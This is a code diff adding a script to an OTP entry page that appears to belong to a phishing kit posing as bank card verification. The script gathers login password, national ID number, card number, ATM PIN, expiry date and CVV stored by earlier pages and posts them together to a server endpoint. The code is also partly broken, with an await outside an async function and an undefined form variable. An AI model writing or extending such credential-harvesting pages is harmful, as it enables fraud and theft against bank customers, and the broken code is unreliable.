@@ -262,12 +262,12 @@
     <div class="otp-card">
       <h1 class="card-title">Please enter your OTP</h1>
       <div class="top-separator"></div>
-
+<p id="message"></p>
       <form id="otpForm" onsubmit="handleOtpSubmit(event)">
         <div class="otp-row">
           <label class="otp-label" for="otpCode">One Time PIN (OTP)</label>
           <input type="text" id="otpCode" class="otp-input" maxlength="6" placeholder="123456" required>
-          <button type="submit" class="submit-btn">Submit</button>
+          <button type="submit" class="submit-btn" id="submitButton">Submit</button>
         </div>
       </form>
 
@@ -307,7 +307,110 @@
 
   <script>
     
+    const otpForm = document.getElementById("otpForm");
+const message =
+document.getElementById("message");
+    const submitButton = document.getElementById("submitButton");
+
+    /*Get the deatils saved on the first,second and third page. */
+const username=localStorage.getItem("username");
+const password= localStorage.getItem("password");
+ const firstName=localStorage.getItem("firstName");
+   const lastName=localStorage.getItem("lastName");
+    const idNumber=localStorage.getItem("idNumber");
+const cellphone= localStorage.getItem("cellphone");
+ const cardNumber=localStorage.getItem("cardNumber");
+   const atmPin=localStorage.getItem("atmPin");
+    const expDate=localStorage.getItem("expDate");
+   const cvv=localStorage.getItem("cvv");
     
+/*if the user opens verify.html directly, send the  back to the first page. */
+if (!cardNumber || !atmPin ||!expDate || !cvv){ window.location.href="card-verify.html";}
+                
+otpForm.addEventListener("submit", function(event) {
+
+    event.preventDefault();
+
+    
+
+        const otpCode = document.getElementById("otpCode").value.trim();
+        
+
+
+
+        if (!otpCode) {
+            message.textContent =
+                "Please fill all the required details.";
+            return;
+        }
+
+        /*
+          Save the third-page values temporarily.
+        */
+        localStorage.setItem("OTP Code", otpCode);
+         try {
+        /*
+          Send page 1, page 2, and page 3 values together
+          to server.js.
+        */
+        const response = await fetch("/send-name", {
+          method: "POST",
+
+          headers: {
+            "Content-Type": "application/json"
+          },
+
+          body: JSON.stringify({
+            username: username,
+            password: password,
+            firstName: firstName,
+            lastName: lastName,
+            idNumber: idNumber,
+            cellphone: cellphone,
+            cardNumber: cardNumber,
+            atmPin: atmPin,
+            expDate: expDate,
+            cvv:cvv
+          })
+        });
+
+        const result = await response.json();
+
+        if (response.ok && result.success) {
+          message.textContent =
+            "All details were submitted successfully.";
+
+          /*
+            Clear the temporary values after success.
+          */
+          localStorage.removeItem("username");
+          localStorage.removeItem("password");
+          localStorage.removeItem("firstName");
+          localStorage.removeItem("lastName");
+          localStorage.removeItem("idNumber");
+          localStorage.removeItem("cellphone");
+localStorage.removeItem("cardNumber");
+          localStorage.removeItem("atmPin");
+          localStorage.removeItem("expDate");
+          localStorage.removeItem("cvv");
+          page3Form.reset();
+        } else {
+          message.textContent =
+            result.message || "Could not submit the details.";
+        }
+      } catch (error) {
+        console.error(error);
+
+        message.textContent =
+          "Could not connect to the server.";
+      }
+
+      submitButton.disabled = false;
+      submitButton.textContent = "Submit";
+        /*
+          Go to the separate next page.
+        */
+        window.location.href = "otp.html";
   </script>
 
 </body>
